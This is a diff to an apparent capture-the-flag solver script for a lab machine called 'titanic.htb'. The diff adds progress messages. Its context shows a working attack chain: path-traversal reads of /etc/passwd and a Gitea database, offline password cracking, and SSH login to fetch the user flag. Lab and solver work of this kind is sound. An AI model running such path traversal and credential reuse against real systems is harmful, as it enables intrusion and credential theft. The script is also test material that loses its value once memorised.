@@ -19,12 +19,14 @@ def main():
     ticket_name=parse_qs(urlparse(booking.headers["Location"]).query)["ticket"][0]
     ticket=http.get(TARGET+"/download",headers=public,params={"ticket":ticket_name},timeout=10)
     assert ticket.status_code==200 and ticket.json()["email"]=="passenger@example.test"
+    print("PASS: booking form and ticket download",flush=True)
     invalid=http.post(TARGET+"/book",headers=public,data={"name":"Invalid","email":"bad","phone":"12345678","date":"2027-06-18","cabin":"Standard"},timeout=10)
     assert invalid.status_code==400 and "valid email" in invalid.text.lower()
     dev={"Host":"dev.titanic.htb"}
     assert http.get(TARGET+"/explore/repos",headers=dev,allow_redirects=False,timeout=10).status_code in (200,302)
     assert http.get(TARGET+"/developer/flask-app",headers=dev,allow_redirects=False,timeout=10).status_code==200
     assert http.get(TARGET+"/developer/docker-config",headers=dev,allow_redirects=False,timeout=10).status_code==200
+    print("PASS: Gitea VHost and both public repositories",flush=True)
     passwd=http.get(TARGET+"/download",headers=public,params={"ticket":"/etc/passwd"},timeout=10)
     assert passwd.status_code==200 and b"root:x:0:0:" in passwd.content
     db=http.get(TARGET+"/download",headers=public,params={"ticket":"/home/developer/gitea/data/gitea/gitea.db"},timeout=15)
@@ -43,10 +45,13 @@ def main():
             recovered=candidate
             break
     assert recovered=="25282528","Gitea password hash did not match the offline candidate list"
+    print("PASS: offline Gitea PBKDF2 password recovery",flush=True)
     ssh=run(["sshpass","-p",recovered,"ssh",*SSH_OPTS,f"developer@{SSH_HOST}","cat /home/developer/user.txt"])
     assert ssh.stdout.strip()==EXPECTED_USER
+    print("PASS: recovered credential authenticates over SSH and retrieves User Flag",flush=True)
     version=run(["sshpass","-p",recovered,"ssh",*SSH_OPTS,f"developer@{SSH_HOST}","/usr/bin/magick --version"])
     assert "ImageMagick 7.1.1-35" in version.stdout
+    print("PASS: official ImageMagick AppImage version check",flush=True)
     print("PASS: booking form, validation and ticket persistence/download")
     print("PASS: hidden Gitea VHost, two public repositories and SQLite file read")
     print("PASS: Gitea PBKDF2-HMAC-SHA256 offline recovery and SSH developer access")
